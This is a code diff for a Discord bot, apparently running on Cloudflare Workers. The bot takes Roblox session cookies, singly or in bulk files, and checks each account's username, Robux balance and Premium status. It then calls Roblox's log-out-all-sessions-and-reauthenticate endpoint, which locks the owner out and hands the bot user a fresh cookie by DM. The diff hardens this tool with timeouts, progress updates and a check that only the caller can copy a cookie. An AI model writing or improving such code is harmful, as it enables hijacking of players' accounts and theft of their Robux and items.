@@ -16,11 +16,12 @@ export default {
 
     if (interaction.type === 2) {
       const commandName = interaction.data.name;
+      const userId = interaction.member?.user?.id || interaction.user.id;
 
       if (commandName === "reset") {
         const rawCookie = interaction.data.options.find(o => o.name === "cookie").value;
         const deferredResponse = Response.json({ type: 5 }); 
-        ctx.waitUntil(handleReset(interaction, rawCookie, env));
+        ctx.waitUntil(handleReset(interaction, rawCookie, userId, env));
         return deferredResponse;
       }
 
@@ -34,7 +35,7 @@ export default {
         if (!attachment) return Response.json({ type: 4, data: { content: "Could not resolve file.", flags: 64 } });
 
         const deferredResponse = Response.json({ type: 5, data: { flags: 64 } });
-        ctx.waitUntil(handleCheck(interaction, attachment.url, env));
+        ctx.waitUntil(handleCheck(interaction, attachment.url, userId, env));
         return deferredResponse;
       }
 
@@ -43,31 +44,53 @@ export default {
 
     if (interaction.type === 3) {
       const customId = interaction.data.custom_id;
+      const userId = interaction.member?.user?.id || interaction.user.id;
+      
       if (customId === "copy_pc" || customId === "copy_mobile") {
-        let cookie = "Cookie expired.";
+        let cookie = "Cookie expired or not found.";
+        let ownerId = "";
+        
         try {
-          if (env.BOT_KV) cookie = await env.BOT_KV.get(`cookie_${interaction.message.id}`) || cookie;
+          if (env.BOT_KV) {
+            cookie = await env.BOT_KV.get(`cookie_${interaction.message.id}`) || cookie;
+            ownerId = await env.BOT_KV.get(`owner_${interaction.message.id}`) || "";
+          }
         } catch(e) {}
-        const formattedCookie = customId === "copy_pc" ? `\`\`\`\n${cookie}\n\`\`\`` : `\`${cookie}\``;
-        return Response.json({ type: 4, data: { content: formattedCookie, flags: 64 } });
+
+        if (userId !== ownerId) {
+          return Response.json({
+            type: 4,
+            data: { content: "❌ **You cannot copy this.** You didn't run this command.", flags: 64 }
+          });
+        }
+
+        const formattedCookie = customId === "copy_pc" 
+          ? `\`\`\`\n${cookie}\n\`\`\`` 
+          : `\`${cookie}\``;
+
+        return Response.json({
+          type: 4,
+          data: { content: formattedCookie, flags: 64 }
+        });
       }
     }
+
     return Response.json({ type: 4, data: { content: "Unknown" } });
   }
 };
 
-async function handleReset(interaction, rawCookie, env) {
+async function handleReset(interaction, rawCookie, userId, env) {
   const token = env.DISCORD_TOKEN;
   const webhookUrl = `https://discord.com/api/v10/webhooks/${interaction.application_id}/${interaction.token}/messages/@original`;
 
   try {
-    await updateDiscord(webhookUrl, token, buildEmbed("**Resetting directly via Roblox API...**"));
+    await updateDiscord(webhookUrl, token, buildEmbed("**Step 1: Getting CSRF Token...**"));
     
     const cleanCookie = extractCookieFromString(rawCookie);
-    const resetResult = await performRobloxReset(cleanCookie);
+    const resetResult = await performRobloxReset(cleanCookie, webhookUrl, token);
 
     if (resetResult.success) {
-      return await sendResetSuccess(webhookUrl, token, resetResult.cookie, env, interaction.member.user.id);
+      return await sendResetSuccess(webhookUrl, token, resetResult.cookie, env, userId);
     } else {
       throw new Error(resetResult.error);
     }
@@ -76,7 +99,7 @@ async function handleReset(interaction, rawCookie, env) {
   }
 }
 
-async function handleCheck(interaction, fileUrl, env) {
+async function handleCheck(interaction, fileUrl, userId, env) {
   const token = env.DISCORD_TOKEN;
   const webhookUrl = `https://discord.com/api/v10/webhooks/${interaction.application_id}/${interaction.token}/messages/@original`;
   const startTime = Date.now();
@@ -99,13 +122,12 @@ async function handleCheck(interaction, fileUrl, env) {
     let totalPremium = 0;
     const outputLines = [];
 
-    const dmChannel = await createDM(interaction.member.user.id, token);
+    const dmChannel = await createDM(userId, token);
     if (!dmChannel) throw new Error("Could not open DMs.");
 
     for (const rawCookie of cookies) {
       const cleanCookie = extractCookieFromString(rawCookie);
       
-      // 1. Validate and get info
       const accountInfo = await fetchAccountInfo(cleanCookie);
       if (!accountInfo.valid) {
         invalidCount++;
@@ -113,8 +135,7 @@ async function handleCheck(interaction, fileUrl, env) {
         continue;
       }
 
-      // 2. Reset (Kill sessions)
-      const resetResult = await performRobloxReset(cleanCookie);
+      const resetResult = await performRobloxReset(cleanCookie, null, null);
       if (!resetResult.success) {
         invalidCount++;
         outputLines.push(`COOKIE VALID BUT RESET FAILED - ${accountInfo.username}`);
@@ -128,7 +149,6 @@ async function handleCheck(interaction, fileUrl, env) {
 
       const finalCookie = resetResult.cookie;
 
-      // 3. Send DM
       const dmEmbed = {
         color: 0xFFFFFF,
         description: `**✧ Cookie Valid!**\n────\n**⭑ Username: ${accountInfo.username}**\n**⭑ Robux: ${accountInfo.robux}**\n**⭑ Premium: ${accountInfo.premium ? 'Yes' : 'No'}**\n\n\`\`\`\n${finalCookie}\n\`\`\``,
@@ -183,7 +203,7 @@ async function fetchAccountInfo(cookie) {
       "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
     };
 
-    const userRes = await fetch("https://users.roblox.com/v1/users/authenticated", { headers });
+    const userRes = await fetchWithTimeout("https://users.roblox.com/v1/users/authenticated", { headers }, 10000);
     if (userRes.status === 401) return { valid: false, error: "Unauthorized (IP Locked/Invalid)" };
     if (!userRes.ok) return { valid: false, error: `Status ${userRes.status}` };
 
@@ -195,10 +215,10 @@ async function fetchAccountInfo(cookie) {
     let premium = false;
 
     try {
-      const robuxRes = await fetch(`https://economy.roblox.com/v1/users/${userId}/currency`, { headers });
+      const robuxRes = await fetchWithTimeout(`https://economy.roblox.com/v1/users/${userId}/currency`, { headers }, 10000);
       if (robuxRes.ok) robux = (await robuxRes.json()).robux || 0;
       
-      const premRes = await fetch(`https://premiumfeatures.roblox.com/v1/users/${userId}/validate-membership`, { headers });
+      const premRes = await fetchWithTimeout(`https://premiumfeatures.roblox.com/v1/users/${userId}/validate-membership`, { headers }, 10000);
       if (premRes.ok) premium = await premRes.json();
     } catch(e) {}
 
@@ -208,7 +228,7 @@ async function fetchAccountInfo(cookie) {
   }
 }
 
-async function performRobloxReset(cookie) {
+async function performRobloxReset(cookie, webhookUrl, token) {
   const baseHeaders = {
     "Cookie": `.ROBLOSECURITY=_|WARNING:-DO-NOT-SHARE-THIS.--Sharing-this-will-allow-someone-to-log-in-as-you-and-to-steal-your-ROBUX-and-items.|_${cookie}`,
     "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
@@ -218,27 +238,31 @@ async function performRobloxReset(cookie) {
   };
 
   try {
-    // 1. Get CSRF Token (Hits logout endpoint)
-    let csrfRes = await fetch("https://auth.roblox.com/v2/logout", { method: "POST", headers: baseHeaders });
+    // 1. Get CSRF
+    let csrfRes = await fetchWithTimeout("https://auth.roblox.com/v2/logout", { method: "POST", headers: baseHeaders }, 15000);
     let csrfToken = csrfRes.headers.get("x-csrf-token");
 
     if (!csrfToken) return { success: false, error: `No CSRF (Status: ${csrfRes.status})` };
 
+    if (webhookUrl && token) {
+      await updateDiscord(webhookUrl, token, buildEmbed("**Step 2: Killing all sessions...**"));
+    }
+
     // 2. Perform Reset
-    let resetRes = await fetch("https://auth.roblox.com/v2/logoutfromallsessionsandreauthenticate", {
+    let resetRes = await fetchWithTimeout("https://auth.roblox.com/v2/logoutfromallsessionsandreauthenticate", {
       method: "POST",
       headers: { ...baseHeaders, "x-csrf-token": csrfToken },
       body: "{}"
-    });
+    }, 15000);
 
     if (resetRes.status === 403) {
       const newCsrf = resetRes.headers.get("x-csrf-token");
       if (newCsrf) {
-        resetRes = await fetch("https://auth.roblox.com/v2/logoutfromallsessionsandreauthenticate", {
+        resetRes = await fetchWithTimeout("https://auth.roblox.com/v2/logoutfromallsessionsandreauthenticate", {
           method: "POST",
           headers: { ...baseHeaders, "x-csrf-token": newCsrf },
           body: "{}"
-        });
+        }, 15000);
       }
     }
 
@@ -259,7 +283,20 @@ async function performRobloxReset(cookie) {
     const errorText = await resetRes.text();
     return { success: false, error: `Roblox Status: ${resetRes.status}. Body: ${errorText.slice(0, 200)}` };
   } catch (e) {
-    return { success: false, error: e.message };
+    return { success: false, error: `Fetch Timeout/Error: ${e.message}` };
+  }
+}
+
+async function fetchWithTimeout(url, options, timeoutMs) {
+  const controller = new AbortController();
+  const timeout = setTimeout(() => controller.abort(), timeoutMs);
+  try {
+    const response = await fetch(url, { ...options, signal: controller.signal });
+    clearTimeout(timeout);
+    return response;
+  } catch (error) {
+    clearTimeout(timeout);
+    throw error;
   }
 }
 
